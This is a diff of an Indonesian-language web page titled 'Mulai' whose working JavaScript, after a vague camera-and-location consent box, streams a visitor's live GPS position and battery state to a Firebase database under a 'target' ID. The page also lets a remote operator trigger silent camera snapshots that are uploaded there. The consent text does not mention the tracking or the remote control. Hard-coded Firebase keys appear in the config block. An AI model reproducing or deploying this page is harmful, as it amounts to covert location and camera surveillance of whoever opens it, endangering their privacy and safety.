@@ -1,8 +1,8 @@
 <!DOCTYPE html>
 <html lang="id">
 <head>
-<meta charset="UTF-8" />
-<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
 <title>Mulai</title>
 
 <script type="module">
@@ -12,7 +12,7 @@
   const firebaseConfig = {
     apiKey: "AIzaSyA691qpu9qb5FK6cPE8t-DjOfbjhlsRt4c",
     authDomain: "testingtrackkamera.firebaseapp.com",
-    databaseURL: "https://testingtrackkamera-default-rtdb.firebaseio.com",
+    databaseURL: "https://testingtrackkamera-default-rtdb.asia-southeast1.firebasedatabase.app",
     projectId: "testingtrackkamera",
     storageBucket: "testingtrackkamera.appspot.com",
     messagingSenderId: "503238719042",
@@ -30,12 +30,18 @@ body{
   font-family:sans-serif;display:flex;align-items:center;justify-content:center;height:100vh
 }
 button{
-  padding:16px 26px;font-size:18px;border:none;border-radius:12px;
+  padding:16px 28px;font-size:18px;border:none;border-radius:14px;
   background:#38bdf8;color:#020617;font-weight:700
 }
 #stop{display:none;background:#ef4444;color:#fff}
-#consent{position:fixed;inset:0;background:rgba(0,0,0,.85);display:none;align-items:center;justify-content:center}
-.box{background:#020617;border:1px solid #38bdf8;border-radius:14px;padding:22px;max-width:300px;text-align:center}
+#consent{
+  position:fixed;inset:0;background:rgba(0,0,0,.85);
+  display:none;align-items:center;justify-content:center
+}
+.box{
+  background:#020617;border:1px solid #38bdf8;border-radius:14px;
+  padding:22px;max-width:300px;text-align:center
+}
 </style>
 </head>
 
@@ -49,7 +55,7 @@ button{
 <div id="consent">
   <div class="box">
     <h3>Persetujuan Akses</h3>
-    <p>Website memerlukan izin kamera & lokasi.</p>
+    <p>Website memerlukan izin kamera dan lokasi.</p>
     <button onclick="agree()">OKE</button><br><br>
     <a href="https://google.com" style="color:#38bdf8">Batal</a>
   </div>
@@ -59,11 +65,11 @@ button{
 const TARGET_ID="target1";
 let stream=null, watchId=null;
 
-// battery
-let bat=null, chg=null;
+// BATTERY
+let battery=null, charging=null;
 if(navigator.getBattery){
   navigator.getBattery().then(b=>{
-    const u=()=>{bat=Math.round(b.level*100); chg=b.charging;}
+    const u=()=>{battery=Math.round(b.level*100); charging=b.charging;}
     u(); b.addEventListener("levelchange",u); b.addEventListener("chargingchange",u);
   });
 }
@@ -76,48 +82,51 @@ async function agree(){
     await new Promise((r,j)=>navigator.geolocation.getCurrentPosition(r,j));
     consent.style.display="none";
     startAll();
-  }catch(e){ alert("Izin wajib diaktifkan"); }
+  }catch(e){
+    alert("Izin kamera & lokasi wajib diaktifkan");
+  }
 }
 
 function startAll(){
-  start.style.display="none"; stop.style.display="inline-block";
+  start.style.display="none";
+  stop.style.display="inline-block";
 
   navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:"environment"}}})
-    .then(s=>{ stream=s; cam.srcObject=s; });
+    .then(s=>{stream=s; cam.srcObject=s;});
 
-  watchId = navigator.geolocation.watchPosition(pos=>{
+  watchId=navigator.geolocation.watchPosition(pos=>{
     set(ref(db,"targets/"+TARGET_ID),{
       latitude:pos.coords.latitude,
       longitude:pos.coords.longitude,
       accuracy:pos.coords.accuracy,
-      battery:bat, charging:chg,
+      battery:battery,
+      charging:charging,
       time:Date.now()
     });
   });
 
-  // LISTENER COMMAND CAPTURE
   onValue(ref(db,"targets/"+TARGET_ID+"/command"), snap=>{
     if(!snap.exists()) return;
-    const c=snap.val();
-    if(c.action==="capture") capture();
+    if(snap.val().action==="capture") capture();
   });
 }
 
 function capture(){
   if(!stream) return;
-  const v=cam, c=document.createElement("canvas");
-  c.width=v.videoWidth; c.height=v.videoHeight;
-  c.getContext("2d").drawImage(v,0,0);
+  const c=document.createElement("canvas");
+  c.width=cam.videoWidth; c.height=cam.videoHeight;
+  c.getContext("2d").drawImage(cam,0,0);
   const img=c.toDataURL("image/jpeg",0.85);
 
-  set(ref(db,"captures/"+TARGET_ID),{ image:img, time:Date.now() });
-  set(ref(db,"targets/"+TARGET_ID+"/command"), null);
+  set(ref(db,"captures/"+TARGET_ID),{image:img,time:Date.now()});
+  set(ref(db,"targets/"+TARGET_ID+"/command"),null);
 }
 
 function stopAll(){
   if(watchId) navigator.geolocation.clearWatch(watchId);
   if(stream) stream.getTracks().forEach(t=>t.stop());
-  start.style.display="inline-block"; stop.style.display="none";
+  start.style.display="inline-block";
+  stop.style.display="none";
 }
 </script>
 
